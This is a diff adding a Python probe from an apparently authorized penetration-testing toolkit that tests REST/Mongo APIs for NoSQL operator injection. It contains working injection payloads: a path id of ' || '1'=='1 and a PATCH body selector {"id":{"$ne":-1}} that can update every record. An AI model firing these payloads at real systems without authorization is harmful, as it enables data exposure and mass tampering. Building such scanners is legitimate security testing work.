@@ -1,0 +1,200 @@
+#!/usr/bin/env python3
+"""NoSQL operator-injection probe (path + JSON body) for REST/Mongo APIs.
+
+The existing `nosqli_probe` targets the LOGIN form (`{$ne:null}` auth bypass).
+This complements it on the rest of the API surface, where NoSQL injection shows
+up two other ways on MEAN/Mongo stacks (both present on OWASP Juice Shop):
+
+  * PATH operator injection — an id taken from the URL path/query is passed to a
+    Mongo query; a selector operator (`[$ne]`, `' || '1'=='1`) in that position
+    broadens the match. We send a benign baseline id and an operator id and flag a
+    materially different / broader response (read-only, safe).
+
+  * BODY selector injection (mass effect) — a write endpoint (PATCH/POST) uses a
+    body field as the Mongo *selector*; `{"id":{"$ne":-1}}` then matches EVERY
+    document. We send a baseline with a non-matching scalar id (affects 0 rows)
+    and an operator id, and flag when the operator version reports affecting
+    MORE rows (modified/nModified/matched count, or a non-empty result array).
+    Only attempted in --mode read_write, and only on mutable-collection-shaped
+    endpoints, with a canary value.
+
+Emits the shared {findings,trace} shape. Bounded, in-scope only, never raises.
+"""
+from __future__ import annotations
+
+import argparse
+import json
+import os
+import re
+import secrets
+import sys
+import time
+from urllib.parse import urlparse
+
+try:
+    import requests
+except Exception as e:  # pragma: no cover
+    print(json.dumps({"error": f"requests not available: {e}", "findings": []}))
+    sys.exit(0)
+
+_UA = "vapt-nosql-body-probe/1.0 (authorized assessment)"
+_TIMEOUT = 12
+_ID_SEG = re.compile(r"^(?:\d{1,12}|[0-9a-fA-F]{8,}|[0-9a-fA-F-]{16,})$")
+# Endpoints whose last path word suggests a mutable collection (for the write test).
+_MUTABLE = re.compile(r"(review|comment|rating|feedback|message|note|post|entry)s?$",
+                      re.IGNORECASE)
+_COUNT_KEYS = ("modified", "nModified", "matched", "matchedCount", "modifiedCount",
+               "affected", "count", "n")
+
+
+def _session(cookie: str = ""):
+    s = requests.Session()
+    s.headers.update({"User-Agent": _UA, "Accept": "*/*",
+                      "Content-Type": "application/json"})
+    if cookie:
+        if cookie.startswith("Authorization=Bearer "):
+            s.headers["Authorization"] = cookie.split("=", 1)[1]
+        else:
+            s.headers["Cookie"] = cookie
+    return s
+
+
+def _redis_any_cookie(run_id: str) -> str:
+    if not run_id:
+        return ""
+    try:
+        import redis
+        r = redis.Redis.from_url(
+            os.environ.get("VAPT_REDIS_URL", "redis://localhost:6379/0"), socket_timeout=3)
+        for slot in ("B", "C", "A"):
+            v = r.get(f"vapt:webcookie:{run_id}:{slot}")
+            if v:
+                return v.decode() if isinstance(v, bytes) else str(v)
+    except Exception:
+        pass
+    return ""
+
+
+def _req(sess, method, url, budget, **kw):
+    if budget[0] <= 0:
+        return None
+    budget[0] -= 1
+    for _ in range(3):
+        try:
+            r = sess.request(method, url, timeout=_TIMEOUT, allow_redirects=False, **kw)
+            time.sleep(0.12)
+            return r
+        except Exception:
+            time.sleep(0.4)
+    return None
+
+
+def _count(body):
+    """Best-effort 'rows affected / returned' from a JSON response."""
+    if isinstance(body, dict):
+        for k in _COUNT_KEYS:
+            v = body.get(k)
+            if isinstance(v, (int, float)):
+                return int(v)
+        for k in ("data", "original", "rows", "results", "orders"):
+            v = body.get(k)
+            if isinstance(v, list):
+                return len(v)
+    if isinstance(body, list):
+        return len(body)
+    return None
+
+
+def _json(resp):
+    try:
+        return resp.json()
+    except Exception:
+        return None
+
+
+def main() -> int:
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--target", required=True)
+    ap.add_argument("--urls", default="")
+    ap.add_argument("--mode", choices=("read", "read_write"), default="read")
+    ap.add_argument("--insecure", action="store_true")
+    args = ap.parse_args()
+    host = urlparse(args.target if "://" in args.target else "//" + args.target).hostname or args.target
+
+    sess = _session(_redis_any_cookie(os.environ.get("VAPT_RUN_ID", "").strip()))
+    if args.insecure:
+        sess.verify = False
+    budget = [80]
+    findings, trace, seen = [], [], set()
+
+    urls = []
+    for u in args.urls.split(","):
+        u = u.strip().split("#")[0]
+        if u.lower().startswith(("http://", "https://")) and (urlparse(u).hostname or "").lower() == host.lower():
+            urls.append(u)
+
+    # ---- PATH operator injection (read-only) ----
+    for u in urls[:50]:
+        p = urlparse(u.split("?")[0])
+        segs = [s for s in p.path.split("/") if s]
+        if len(segs) < 2 or not _ID_SEG.match(segs[-1]):
+            continue
+        base = f"{p.scheme}://{p.netloc}"
+        root = base + "/" + "/".join(segs[:-1])
+        key = ("path", root)
+        if key in seen:
+            continue
+        seen.add(key)
+        rb = _req(sess, "GET", f"{root}/{secrets.token_hex(4)}", budget)   # non-matching
+        ri = _req(sess, "GET", f"{root}/" + "%27%20%7C%7C%20%271%27%3D%3D%271", budget)  # ' || '1'=='1
+        if rb is None or ri is None:
+            continue
+        cb, ci = _count(_json(rb)), _count(_json(ri))
+        trace.append({"url": root, "baseline_status": rb.status_code,
+                      "inj_status": ri.status_code, "baseline_n": cb, "inj_n": ci})
+        if ri.status_code == 200 and cb is not None and ci is not None and ci > max(cb, 0):
+            findings.append({
+                "type": "nosql_injection", "severity": "high", "url": f"{root}/<id>",
+                "param": "path-id", "confirmed": True,
+                "evidence": (f"path operator injection broadened results "
+                             f"(baseline id returned {cb}, operator returned {ci})"),
+            })
+
+    # ---- BODY selector injection (mass effect) — write, gated ----
+    if args.mode == "read_write":
+        for u in urls[:50]:
+            p = urlparse(u.split("?")[0])
+            segs = [s for s in p.path.split("/") if s]
+            if not segs or not _MUTABLE.search(segs[-1]):
+                continue
+            key = ("body", u)
+            if key in seen:
+                continue
+            seen.add(key)
+            canary = "vaptnosql" + secrets.token_hex(3)
+            baseline = _req(sess, "PATCH", u, budget,
+                            json={"id": secrets.token_hex(8), "message": canary})
+            inj = _req(sess, "PATCH", u, budget,
+                       json={"id": {"$ne": -1}, "message": canary})
+            if baseline is None or inj is None:
+                continue
+            cb = _count(_json(baseline)) or 0
+            ci = _count(_json(inj))
+            trace.append({"url": u, "baseline_status": baseline.status_code,
+                          "inj_status": inj.status_code, "baseline_n": cb, "inj_n": ci})
+            if inj.status_code == 200 and ci is not None and ci > max(cb, 0):
+                findings.append({
+                    "type": "nosql_injection", "severity": "critical", "url": u,
+                    "param": "id", "confirmed": True,
+                    "evidence": (f"body selector {{\"id\":{{\"$ne\":-1}}}} affected {ci} "
+                                 f"documents (baseline scalar id affected {cb}) -> "
+                                 f"NoSQL mass-assignment/update"),
+                })
+
+    print(json.dumps({"findings": findings, "trace": trace[:20],
+                      "budget_used": 80 - budget[0], "urls": len(urls)}))
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
